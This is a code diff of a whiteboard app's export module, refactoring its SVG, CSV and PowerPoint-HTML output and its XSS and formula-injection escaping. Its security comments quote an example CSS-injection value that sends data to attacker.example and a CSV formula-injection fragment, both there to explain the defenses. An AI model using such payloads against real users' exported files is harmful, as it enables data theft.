@@ -14,21 +14,46 @@
 import { cropWindow, isImageCrop } from "./image-crop";
 import { stampsLine } from "./stamps";
 import { THEME_COLORS } from "@/lib/theme/boot-script";
+import { guardFormula } from "@/lib/utils/csv";
 import { BLANK_IMAGE } from "@/lib/utils/export-skip";
+import { wellFormed } from "@/lib/utils/well-formed";
 import { objectText } from "./search";
 import type {
   Whiteboard,
+  WhiteboardMindMapNode,
   WhiteboardObject,
   WhiteboardText,
   WhiteboardCommentThread,
 } from "@/lib/stores/workspace-types";
-import { boundingBoxOfFlatPoints, boundingBoxOfPoints, type Rect } from "@/lib/geometry/bbox";
+import {
+  boundingBoxOfFlatPoints,
+  normalizedRect,
+  rectUnion,
+  rotateRect,
+  type Rect,
+} from "@/lib/geometry/bbox";
 import { pdfOfImages, type PdfPage } from "@/lib/whiteboard/pdf-file";
 import { routeConnector, arrowheadPoints } from "@/lib/geometry/path-routing";
 import { flatPointsToPath } from "@/lib/whiteboard/freehand";
 import { plainLines } from "@/lib/whiteboard/plain-lines";
-import { LIGHT_PAPER, onPaper, type BoardPaper } from "@/lib/whiteboard/paper-ink";
+import { textSide } from "@/lib/whiteboard/text-side";
+import { cardStatusLabel } from "@/app/(tools)/canvas/lib/kanban-columns";
+import { LIGHT_PAPER, inkOnLight, onPaper, type BoardPaper } from "@/lib/whiteboard/paper-ink";
 import { isShapeObject, isShapeVariant, opacityOf, shapePath } from "@/lib/whiteboard/shape-kinds";
+import { diagramKind } from "./diagram-kinds";
+import { branchColors, hiddenTopics, mindMapEdges } from "./mind-map-layout";
+import {
+  cardWordsSvg,
+  diagramShapeSvg,
+  escapeAttr,
+  escapeXml,
+  linesSvg,
+  noteWordsSvg,
+  shapeWordsSvg,
+  tableSvg,
+  topicSvg,
+  wrapLines,
+} from "./svg-boxes";
 
 /**
  * Starts fetching the image library as an Export menu opens, so a picture
@@ -90,6 +115,8 @@ const SVG_COLORS = {
     page: "#0b0f17",
     ground: "#0b0f17",
     card: "#1e293b",
+    panel: "#0f172a",
+    head: "#1a2436",
     line: "#475569",
     ink: "#e5e7eb",
     soft: "#94a3b8",
@@ -99,12 +126,17 @@ const SVG_COLORS = {
     page: LIGHT_PAPER,
     ground: "#ffffff",
     card: "#ffffff",
+    panel: "#ffffff",
+    head: "#e9eeed",
     line: "#7b8a90",
     ink: "#17242a",
     soft: "#52626a",
     blue: "#1d4ed8",
   },
 } as const;
+
+/** Each line of a drawing's text reads in its own language's direction, as on the board (globals.css). */
+const TEXT_DIRECTION_SVG = "<style>text, tspan, div { unicode-bidi: plaintext }</style>";
 
 /** Which part of the board a picture takes, and how. */
 export interface CaptureOptions {
@@ -226,31 +258,18 @@ function downloadBlob(blob: Blob, filename: string): void {
 export function exportPptx(
   board: import("@/lib/stores/workspace-types").Whiteboard,
   objects: readonly import("@/lib/stores/workspace-types").WhiteboardObject[],
-  filename = "canvas.html"
+  filename = "canvas.html",
+  onBoard = objects
 ): void {
   // Reuse the SVG export to get the same XSS-safe attribute escaping
   // and full type coverage. The browser saves SVG as base64 inside the
   // anchor, but that breaks Office's HTML reader; we inline the SVG.
-  const allPoints: { x: number; y: number }[] = [];
-  for (const o of objects) {
-    allPoints.push({ x: o.x, y: o.y });
-    allPoints.push({ x: o.x + o.w, y: o.y + o.h });
-  }
-  if (allPoints.length === 0) return;
-  // Re-derive a fresh SVG string using the same walker as exportSvg.
-  // We could refactor exportSvg to return the string instead of
-  // download, but inline here for brevity.
+  if (objects.length === 0) return;
   // SECURITY: board.name is user-controlled (and interpolated into
   // <title>, <h1>, and the <img alt=…> attribute below). Use the
   // shared `escapeHtml` helper.
   const escName = escapeHtml(board.name || "Canvas");
-  // Use the SVG export internals — we duplicate the bbox/walker logic
-  // rather than refactor because the export.ts SVG path writes directly
-  // to a data URL. For PowerPoint we need the inline string.
-  // Simpler: rely on the actual SVG download as a sibling step, and
-  // produce an HTML wrapper that references it would be cross-origin.
-  // Inline it here directly:
-  const dataUrl = svgDataUrlOf(board, objects);
+  const dataUrl = svgDataUrlOf(board, objects, onBoard);
   const colors = SVG_COLORS[paperNow()];
   const html = `<!doctype html>
 <html xmlns:o="urn:schemas-microsoft-com:office:office"
@@ -285,31 +304,80 @@ export function exportPptx(
   setTimeout(() => URL.revokeObjectURL(url), 60_000);
 }
 
-/** Internal helper: reuse the same SVG generator as exportSvg but
- * return a data URL instead of triggering a download. */
+/** What the board draws straight, whatever angle was once saved on it. */
+const DRAWN_STRAIGHT: ReadonlySet<WhiteboardObject["type"]> = new Set<WhiteboardObject["type"]>([
+  "freehand",
+  "kanban",
+  "voting",
+  "embed",
+  "line",
+  "arrow",
+  "connector",
+]);
+
+/** The angle `o` is drawn at, degrees. */
+const turnOf = (o: WhiteboardObject): number =>
+  DRAWN_STRAIGHT.has(o.type) ? 0 : Number(o.rotation) || 0;
+
+/**
+ * The box `objects` take on the board, turned ones with their corners,
+ * which the drawing is cut to. A connector has none of its own (it's
+ * stored at 0,0 with no size): counted as one, it put the board's origin
+ * into every drawing, mostly empty space for a board that starts away from
+ * there. It counts by its middle, which can be dragged well away from what
+ * it joins.
+ */
+function drawnBox(objects: readonly WhiteboardObject[]): Rect {
+  const byId = new Map(objects.map((o) => [o.id, o]));
+  const boxes = objects.flatMap((o) => {
+    if (o.type !== "connector") return [rotateRect(normalizedRect(o), turnOf(o))];
+    const [from, to] = [byId.get(o.fromId), byId.get(o.toId)];
+    if (!from || !to) return [];
+    const path = routeConnector(from, to, o.routing, o.fromAnchor, o.toAnchor, o.bend);
+    return path.d ? [{ ...path.middle, w: 0, h: 0 }] : [];
+  });
+  return boxes.length > 0 ? boxes.reduce(rectUnion) : { x: 0, y: 0, w: 0, h: 0 };
+}
+
+const isTopic = (o: WhiteboardObject): o is WhiteboardMindMapNode => o.type === "mindMapNode";
+
+/**
+ * `taken` drawn as an SVG, as a data URL: the SVG export, and the PowerPoint
+ * file's picture. `onBoard` is the whole board, for a selection or a frame of it.
+ */
 function svgDataUrlOf(
-  board: import("@/lib/stores/workspace-types").Whiteboard,
-  objects: readonly import("@/lib/stores/workspace-types").WhiteboardObject[]
+  board: Whiteboard,
+  taken: readonly WhiteboardObject[],
+  onBoard: readonly WhiteboardObject[]
 ): string {
-  const allPoints: { x: number; y: number }[] = [];
-  for (const o of objects) {
-    allPoints.push({ x: o.x, y: o.y });
-    allPoints.push({ x: o.x + o.w, y: o.y + o.h });
-  }
-  const bbox = boundingBoxOfPoints(allPoints);
+  // As the board: a collapsed topic's branch isn't drawn, and it says how many it hides.
+  const folded = hiddenTopics(onBoard);
+  const objects = taken.filter((o) => !folded.ids.has(o.id));
+  const around: Around = {
+    objects: onBoard,
+    colors: branchColors(onBoard.filter(isTopic)),
+    folded: folded.counts,
+  };
+  const bbox = drawnBox(objects);
   const pad = 40;
   const W = Math.max(800, bbox.w + pad * 2);
   const H = Math.max(600, bbox.h + pad * 2);
   const offX = -bbox.x + pad;
   const offY = -bbox.y + pad;
-  const elems: string[] = [];
+  // A mind map's lines go under everything, as on the board.
+  const elems = mindMapEdges(objects.filter(isTopic)).map(
+    (e) =>
+      `<path d="${e.d}" transform="translate(${offX} ${offY})" fill="none" stroke="${escapeAttr(around.colors.get(e.id) ?? "rgba(148, 163, 184, 0.7)")}" stroke-width="${e.main ? 2.5 : 1.75}" stroke-linecap="round" />`
+  );
   const objectById = new Map(objects.map((o) => [o.id, o]));
   const paper = paperNow();
+  // In z-order, back to front.
   const ordered = [...onPaper(objects, paper)].sort((a, b) => a.z - b.z);
-  for (const o of ordered) elems.push(svgForObject(o, offX, offY, objectById, paper));
+  for (const o of ordered) elems.push(svgForObject(o, offX, offY, objectById, paper, around));
   const svg = `<?xml version="1.0" encoding="UTF-8"?>
-<svg xmlns="http://www.w3.org/2000/svg" width="${W}" height="${H}" viewBox="0 0 ${W} ${H}">
+<svg xmlns="http://www.w3.org/2000/svg" width="${W}" height="${H}" viewBox="0 0 ${W} ${H}" font-family="ui-sans-serif, system-ui, sans-serif">
 <rect x="0" y="0" width="${W}" height="${H}" fill="${SVG_COLORS[paper].page}"/>
+${TEXT_DIRECTION_SVG}
 <title>${escapeXml(board.name)}</title>
 ${elems.join("\n")}
 </svg>`;
@@ -318,8 +386,8 @@ ${elems.join("\n")}
 
 /**
  * CSV export — one row per text-bearing object. Columns: id, type,
- * frame (label of containing frame, if any), content, tags, x, y.
- * Useful for analysing brainstorm output offline.
+ * frame (the frame or kanban column it's in, by `places`), content, tags,
+ * x, y. Useful for analysing brainstorm output offline.
  *
  * The output is prefixed with a UTF-8 BOM (`﻿`) so Excel/LibreOffice
  * detect the encoding instead of defaulting to the OS locale codepage —
@@ -333,16 +401,16 @@ export function exportCsv(
     x: number;
     y: number;
     tags?: string[];
-    frameId?: string;
   }[] &
     readonly import("@/lib/stores/workspace-types").WhiteboardObject[],
+  /**
+   * What each object is in, by its id, worked out from where things are on
+   * the whole board (canvas/lib/board-list placeNames): an object's own
+   * `frameId` is missing on one a frame was drawn round, and old on others.
+   */
+  places: ReadonlyMap<string, string>,
   filename = "canvas.csv"
 ): void {
-  const frameLabels = new Map<string, string>();
-  for (const o of objects) {
-    if (o.type === "frame" && "label" in o)
-      frameLabels.set(o.id, (o as { label: string }).label || "");
-  }
   // Excel / LibreOffice / Sheets interpret a cell as a formula when its
   // first character is `=`, `+`, `-`, `@`, TAB, or CR. A board exported by
   // one user and opened by another could otherwise be a vector for
@@ -354,9 +422,11 @@ export function exportCsv(
   // SECOND line starts with `=` is preserved inside `"..."` quoting and
   // Excel reads each line of a quoted cell as a continuation — so the
   // formula on line 2 still executes. Quote-prefix every line that
-  // begins with a dangerous char.
+  // begins with a dangerous char. The whole cell is judged again at the
+  // end: "-5" is a number only when nothing follows it ("-5" over
+  // "*cmd|…" is one formula).
   const escapeCsv = (s: string) => {
-    const guarded = s
+    const lines = s
       .split(/(\r\n|\r|\n)/)
       .map((part) => {
         // The capturing split keeps the line separators as their own
@@ -365,21 +435,20 @@ export function exportCsv(
         // before every CR (e.g. a Windows-pasted "\r\n" cell). Only guard
         // actual content lines.
         if (part === "\r\n" || part === "\r" || part === "\n") return part;
-        return /^[=+\-@\t\r]/.test(part) ? `'${part}` : part;
+        return guardFormula(part);
       })
       .join("");
-    return `"${guarded.replace(/"/g, '""')}"`;
+    return `"${guardFormula(lines).replace(/"/g, '""')}"`;
   };
   const rows: string[] = ["id,type,frame,content,tags,x,y"];
   for (const o of objects) {
     const text = objectText(o) ?? "";
     if (text.length === 0 && o.type !== "card") continue;
-    const frame = o.frameId ? (frameLabels.get(o.frameId) ?? "") : "";
     rows.push(
       [
         escapeCsv(o.id),
         o.type,
-        escapeCsv(frame),
+        escapeCsv(places.get(o.id) ?? ""),
         escapeCsv(text.replace(/\n/g, " ").trim()),
         escapeCsv((o.tags ?? []).join(",")),
         Math.round(o.x),
@@ -393,7 +462,8 @@ export function exportCsv(
   // expects CRLF between rows; bare `\n` produces a single-line cell
   // in Excel 2007 and some legacy CSV consumers.
   const csvText = "﻿" + rows.join("\r\n");
-  const dataUrl = `data:text/csv;charset=utf-8,${encodeURIComponent(csvText)}`;
+  // Half an emoji, left where a long text was cut, would stop the whole file.
+  const dataUrl = `data:text/csv;charset=utf-8,${encodeURIComponent(wellFormed(csvText))}`;
   triggerDownload(dataUrl, filename);
 }
 
@@ -413,42 +483,26 @@ export function exportJson(
   triggerDownload(dataUrl, filename);
 }
 
+/** `onBoard`: the whole board, when `objects` are a selection or a frame of it. */
 export function exportSvg(
   board: Whiteboard,
   objects: readonly WhiteboardObject[],
-  filename = "canvas.svg"
+  filename = "canvas.svg",
+  onBoard = objects
 ): void {
-  // Compute bbox of everything so we can size the SVG to fit.
-  const allPoints: { x: number; y: number }[] = [];
-  for (const o of objects) {
-    allPoints.push({ x: o.x, y: o.y });
-    allPoints.push({ x: o.x + o.w, y: o.y + o.h });
-  }
-  const bbox = boundingBoxOfPoints(allPoints);
-  const pad = 40;
-  const W = Math.max(800, bbox.w + pad * 2);
-  const H = Math.max(600, bbox.h + pad * 2);
-  const offX = -bbox.x + pad;
-  const offY = -bbox.y + pad;
+  triggerDownload(svgDataUrlOf(board, objects, onBoard), filename);
+}
 
-  const elems: string[] = [];
-  const objectById = new Map(objects.map((o) => [o.id, o]));
-
-  // Render in z-order — back to front.
-  const paper = paperNow();
-  const ordered = [...onPaper(objects, paper)].sort((a, b) => a.z - b.z);
-  for (const o of ordered) {
-    elems.push(svgForObject(o, offX, offY, objectById, paper));
-  }
-
-  const svg = `<?xml version="1.0" encoding="UTF-8"?>
-<svg xmlns="http://www.w3.org/2000/svg" width="${W}" height="${H}" viewBox="0 0 ${W} ${H}">
-<rect x="0" y="0" width="${W}" height="${H}" fill="${SVG_COLORS[paper].page}"/>
-<title>${escapeXml(board.name)}</title>
-${elems.join("\n")}
-</svg>`;
-  const dataUrl = `data:image/svg+xml;charset=utf-8,${encodeURIComponent(svg)}`;
-  triggerDownload(dataUrl, filename);
+/**
+ * What an object's drawing takes from the rest of the board, exported with it
+ * or not: a card its column's name, a topic its branch's colour and count
+ * (./mind-map-layout).
+ */
+interface Around {
+  objects: readonly WhiteboardObject[];
+  colors: ReadonlyMap<string, string>;
+  /** How many topics each collapsed one hides. */
+  folded: ReadonlyMap<string, number>;
 }
 
 function svgForObject(
@@ -456,12 +510,17 @@ function svgForObject(
   offX: number,
   offY: number,
   byId: Map<string, WhiteboardObject>,
-  paper: BoardPaper
+  paper: BoardPaper,
+  around: Around
 ): string {
-  const svg = opaqueSvgForObject(o, offX, offY, byId, SVG_COLORS[paper]);
+  const svg = opaqueSvgForObject(o, offX, offY, byId, paper, around);
   const opacity = isShapeObject(o) || o.type === "image" ? opacityOf(o) : 1;
   const drawn = svg && opacity < 1 ? `<g opacity="${opacity}">${svg}</g>` : svg;
-  return drawn + stampsSvg(o, offX, offY);
+  const stamped = drawn + stampsSvg(o, offX, offY);
+  const turn = turnOf(o);
+  if (turn % 360 === 0 || !stamped) return stamped;
+  const middle = `${o.x + offX + o.w / 2} ${o.y + offY + o.h / 2}`;
+  return `<g transform="rotate(${turn} ${middle})">${stamped}</g>`;
 }
 
 /** The stamps people left on `o`, along its foot (the board's stamp-badges). */
@@ -477,8 +536,10 @@ function opaqueSvgForObject(
   offX: number,
   offY: number,
   byId: Map<string, WhiteboardObject>,
-  c: (typeof SVG_COLORS)[BoardPaper]
+  paper: BoardPaper,
+  around: Around
 ): string {
+  const c = SVG_COLORS[paper];
   const x = o.x + offX;
   const y = o.y + offY;
   // SECURITY: every value that lands in an SVG attribute below could be
@@ -491,30 +552,34 @@ function opaqueSvgForObject(
   // are safe.
   switch (o.type) {
     case "sticky":
-      // SECURITY: `o.textColor` lands INSIDE a `style="..."` declaration
-      // — escapeAttr only HTML-encodes the value, but the browser then
-      // CSS-parses the result, where a value like
-      //   red;background-image:url(http://attacker.example/?steal=…)
-      // would inject an extra `background-image` rule (data exfiltration
-      // when the exported SVG is opened in a browser). object-validator
-      // already restricts colors at ingest, but apply the strict CSS
-      // color whitelist here too — defense-in-depth and protection for
-      // legacy data that pre-dates the validator.
-      return `<g><rect x="${x}" y="${y}" width="${o.w}" height="${o.h}" fill="${escapeAttr(o.color)}" rx="6" />
-<foreignObject x="${x}" y="${y}" width="${o.w}" height="${o.h}">
-  <div xmlns="http://www.w3.org/1999/xhtml" style="font:14px sans-serif;color:${safeStyleColor(o.textColor, "#0b0f17")};padding:10px;box-sizing:border-box;white-space:pre-wrap;word-wrap:break-word;">${escapeXml(plainLines(o.content).join("\n"))}</div>
-</foreignObject></g>`;
+      return `<g><rect x="${x}" y="${y}" width="${o.w}" height="${o.h}" fill="${escapeAttr(o.color)}" rx="6" />${noteWordsSvg(o, x, y)}</g>`;
     case "rect":
-      if (isShapeVariant(o.variant)) {
-        return `<path d="${shapePath(o.variant, x, y, o.w, o.h)}" fill="${escapeAttr(o.fill ?? "none")}" stroke="${escapeAttr(o.stroke ?? c.line)}" stroke-width="${o.strokeWidth ?? 1}" />`;
-      }
-      return `<rect x="${x}" y="${y}" width="${o.w}" height="${o.h}" fill="${escapeAttr(o.fill ?? "none")}" stroke="${escapeAttr(o.stroke ?? c.line)}" stroke-width="${o.strokeWidth ?? 1}" />`;
     case "ellipse":
-      return `<ellipse cx="${x + o.w / 2}" cy="${y + o.h / 2}" rx="${o.w / 2}" ry="${o.h / 2}" fill="${escapeAttr(o.fill ?? "none")}" stroke="${escapeAttr(o.stroke ?? c.line)}" stroke-width="${o.strokeWidth ?? 1}" />`;
     case "diamond":
-      return `<polygon points="${x + o.w / 2},${y} ${x + o.w},${y + o.h / 2} ${x + o.w / 2},${y + o.h} ${x},${y + o.h / 2}" fill="${escapeAttr(o.fill ?? "none")}" stroke="${escapeAttr(o.stroke ?? c.line)}" stroke-width="${o.strokeWidth ?? 1}" />`;
-    case "triangle":
-      return `<polygon points="${x + o.w / 2},${y} ${x + o.w},${y + o.h} ${x},${y + o.h}" fill="${escapeAttr(o.fill ?? "none")}" stroke="${escapeAttr(o.stroke ?? c.line)}" stroke-width="${o.strokeWidth ?? 1}" />`;
+    case "triangle": {
+      const look = `fill="${escapeAttr(o.fill ?? "none")}" stroke="${escapeAttr(o.stroke ?? c.line)}" stroke-width="${o.strokeWidth ?? 1}"${o.dashed ? ` stroke-dasharray="6 4"` : ""}`;
+      let outline: string;
+      if (o.type === "rect" && isShapeVariant(o.variant)) {
+        outline = `<path d="${shapePath(o.variant, x, y, o.w, o.h)}" ${look} />`;
+      } else if (o.type === "rect") {
+        outline = `<rect x="${x}" y="${y}" width="${o.w}" height="${o.h}" ${look} />`;
+      } else if (o.type === "ellipse") {
+        outline = `<ellipse cx="${x + o.w / 2}" cy="${y + o.h / 2}" rx="${o.w / 2}" ry="${o.h / 2}" ${look} />`;
+      } else if (o.type === "diamond") {
+        outline = `<polygon points="${x + o.w / 2},${y} ${x + o.w},${y + o.h / 2} ${x + o.w / 2},${y + o.h} ${x},${y + o.h / 2}" ${look} />`;
+      } else {
+        outline = `<polygon points="${x + o.w / 2},${y} ${x + o.w},${y + o.h} ${x},${y + o.h}" ${look} />`;
+      }
+      return outline + shapeWordsSvg(o, x, y);
+    }
+    case "table":
+      return tableSvg(o, x, y, c);
+    case "mindMapNode":
+      return topicSvg(o, x, y, c, around.colors.get(o.id), around.folded.get(o.id));
+    case "diagramShape": {
+      const own = o.stroke ?? diagramKind(o.kind)?.tint ?? "#94a3b8";
+      return diagramShapeSvg(o, x, y, c, paper === "light" ? inkOnLight(own) : own);
+    }
     case "line":
     case "arrow": {
       const x2 = x + o.w;
@@ -632,10 +697,18 @@ ${o.label ? `<text x="${x + o.w / 2}" y="${y + 14}" font-size="11" fill="${c.sof
     case "voting": {
       // Render the question + option list. Tallies only shown if revealed.
       const total = Object.keys(o.votes).length;
-      const optsText = o.options.slice(0, 8).join(" · ");
+      const column = { x: x + 10, w: o.w - 20 };
+      const asked = wrapLines(o.question || "Untitled vote", column.w, 13);
+      const offered = wrapLines(o.options.join(" · "), column.w, 11);
+      const words =
+        linesSvg(asked, column, y + 7, { size: 13, lineHeight: 1.3, fill: c.ink, weight: 600 }) +
+        linesSvg(offered, column, y + 12 + asked.length * 17, {
+          size: 11,
+          lineHeight: 1.35,
+          fill: c.soft,
+        });
       return `<g><rect x="${x}" y="${y}" width="${o.w}" height="${o.h}" fill="${c.ground}" stroke="${c.line}" stroke-width="2" rx="10" />
-<text x="${x + 10}" y="${y + 20}" font-size="13" fill="${c.ink}" font-weight="600">${escapeXml((o.question || "Untitled vote").slice(0, 40))}</text>
-<text x="${x + 10}" y="${y + 40}" font-size="11" fill="${c.soft}">${escapeXml(optsText)}</text>
+${words}
 <text x="${x + 10}" y="${y + o.h - 10}" font-size="10" fill="${c.soft}">${total} vote${total === 1 ? "" : "s"}${o.revealed ? "" : " (hidden)"}</text></g>`;
     }
     case "card": {
@@ -643,14 +716,14 @@ ${o.label ? `<text x="${x + o.w / 2}" y="${y + 14}" font-size="11" fill="${c.sof
       const cardColor = escapeAttr(o.color ?? "#00f0ff");
       const chips: string[] = [];
       if (o.assignee) chips.push(`@${o.assignee}`);
+      if (o.due) chips.push(`due ${o.due.slice(0, 10)}`);
+      chips.push(...(o.tags ?? []).slice(0, 3));
       if (typeof o.points === "number") chips.push(`${o.points}pt`);
-      if (o.status) chips.push(o.status.replace("_", " "));
-      const chipText = chips.join(" · ");
+      const column = cardStatusLabel(o, around.objects);
+      if (column) chips.push(column);
       return `<g><rect x="${x}" y="${y}" width="${o.w}" height="${o.h}" fill="${c.card}" stroke="${c.line}" stroke-width="1" rx="6" />
 <rect x="${x}" y="${y}" width="4" height="${o.h}" fill="${cardColor}" />
-<text x="${x + 10}" y="${y + 18}" font-size="13" fill="${c.ink}" font-weight="600">${escapeXml((o.title || "Card").slice(0, 50))}</text>
-${o.description ? `<text x="${x + 10}" y="${y + 36}" font-size="11" fill="${c.soft}">${escapeXml(o.description.slice(0, 60))}</text>` : ""}
-${chipText ? `<text x="${x + 10}" y="${y + o.h - 10}" font-size="10" fill="${c.soft}">${escapeXml(chipText)}</text>` : ""}</g>`;
+${cardWordsSvg(o, x, y, c, chips)}</g>`;
     }
     case "kanban": {
       // Render the frame outline + column dividers + headers.
@@ -686,10 +759,11 @@ function textSvg(o: WhiteboardText, x: number, y: number): string {
   const wraps = Math.round(o.h / lineHeight) > lines.length;
   const most = Math.max(1, Math.floor(o.w / (o.fontSize * LETTER_EM)));
   const drawn = wraps ? lines.flatMap((line) => wrapLine(line, most)) : lines;
+  const align = o.align ?? textSide(o.content);
   const [at, anchor] =
-    o.align === "center"
+    align === "center"
       ? [x + o.w / 2, "middle"]
-      : o.align === "right"
+      : align === "right"
         ? [x + o.w, "end"]
         : [x, "start"];
   const spans = drawn
@@ -726,47 +800,6 @@ function lineLabelSvg(
 function unitVec(dx: number, dy: number): { x: number; y: number } {
   const len = Math.hypot(dx, dy);
   return len === 0 ? { x: 1, y: 0 } : { x: dx / len, y: dy / len };
-}
-
-function escapeXml(s: string): string {
-  return s
-    .replace(/&/g, "&amp;")
-    .replace(/</g, "&lt;")
-    .replace(/>/g, "&gt;")
-    .replace(/"/g, "&quot;")
-    .replace(/'/g, "&apos;");
-}
-
-/**
- * Same escaping rules as escapeXml — safe for attribute values too — but
- * tolerates non-string inputs (legacy data may have a number where we
- * expect a string). Anything non-string is coerced via String().
- */
-function escapeAttr(s: string | number | undefined | null): string {
-  if (s === undefined || s === null) return "";
-  return escapeXml(typeof s === "string" ? s : String(s));
-}
-
-/**
- * Strict CSS color whitelist for values that flow into a `style=` attribute
- * fragment (NOT an SVG `fill=`/`stroke=` attribute — the browser parses
- * those as CSS color references and ignores garbage). Used by the sticky
- * foreignObject path where the color lands inside `style="...color:X..."`.
- * A value containing `;` would otherwise inject extra declarations.
- * Mirrors the SAFE_CSS_COLOR_RE in object-validator.ts.
- */
-function safeStyleColor(color: string | null | undefined, fallback: string): string {
-  if (typeof color !== "string") return fallback;
-  const trimmed = color.trim();
-  if (trimmed.length === 0 || trimmed.length > 64) return fallback;
-  if (
-    !/^(?:#[0-9a-fA-F]{3,8}|rgba?\([0-9.,%\s]+\)|hsla?\([0-9.,%\s]+\)|[a-zA-Z]{1,32})$/.test(
-      trimmed
-    )
-  ) {
-    return fallback;
-  }
-  return trimmed;
 }
 
 /**
